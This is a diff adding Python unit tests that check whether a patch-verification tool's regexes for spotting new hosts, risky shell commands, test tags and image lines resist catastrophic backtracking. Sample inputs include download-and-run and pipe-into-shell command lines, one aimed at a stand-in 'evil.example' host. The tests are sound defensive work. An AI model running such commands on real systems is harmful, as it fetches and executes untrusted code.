@@ -1170,5 +1170,47 @@ class ReplyVerification(unittest.TestCase):
         self.assertNotIn("secrets.LLM_MODEL", text)
 
 
+class RegexCost(unittest.TestCase):
+    """Patterns that see attacker-controlled text must stay fast (CodeQL py/redos). With the
+    patterns these replaced, each input below took over a second."""
+
+    def fast(self, fn, *args):
+        start = time.time()
+        result = fn(*args)
+        self.assertLess(time.time() - start, 0.5)
+        return result
+
+    def test_bare_host_is_linear(self):
+        self.fast(verify_patch.BARE_HOST.search, "wget " + "!." * 5000 + "!")
+        self.assertEqual([m.group(1) for m in verify_patch.BARE_HOST.finditer("wget a.b.example.com:8080/x")],
+                         ["a.b.example.com"])
+
+    def test_bare_host_keeps_a_trailing_dot(self):
+        # "evil.example." resolves to the same host as "evil.example", so it is still a new domain.
+        self.assertEqual([m.group(1) for m in verify_patch.BARE_HOST.finditer("curl -fsSL evil.example./x.sh")],
+                         ["evil.example."])
+
+    def test_risky_commands_are_linear(self):
+        risky = {why: pattern for pattern, why in verify_patch.RISKY}
+        self.fast(re.findall, risky["pipes into a shell"], "echo | env " + "===== " * 12 + "x", re.I)
+        self.fast(re.findall, risky["downloads a script, then runs it"], "curl " * 600 + "-o " + "x" * 800, re.I)
+        self.assertTrue(re.search(risky["pipes into a shell"], "curl -s x | env A=1 B=c=d sh", re.I))
+        self.assertTrue(re.search(risky["downloads a script, then runs it"], "curl -L x -o i.sh && sudo bash i.sh",
+                                  re.I))
+
+    def test_tags_and_images_are_linear(self):
+        self.fast(verify_patch.TEST_TAG.findall, "<!-- @test " * 16000)
+        self.fast(verify_patch.IMAGE_LINE.search, "FROM" + " " * 16000 + "#")
+        self.assertEqual(verify_patch.TEST_TAG.findall("<!-- @test:id=a\n  timeout=5 -->"), ["test"])
+        self.assertEqual([m.group(1) for m in verify_patch.IMAGE_LINE.finditer("FROM  --platform=x  rocm/a:1")],
+                         ["rocm/a:1"])
+
+    def test_attribution_and_closing_words_are_linear(self):
+        self.assertFalse(self.fast(common.is_attribution, "Co-authored-by:" + " " * 300 + "<"))
+        self.fast(publish.defuse, "fixes" + " " * 12000 + "x")
+        self.assertTrue(common.is_attribution("Co-authored-by: Claude <noreply@anthropic.com>"))
+        self.assertEqual(publish.defuse("Fixes:  #12"), "Fixes:  `#12`")
+
+
 if __name__ == "__main__":
     unittest.main(verbosity=2)
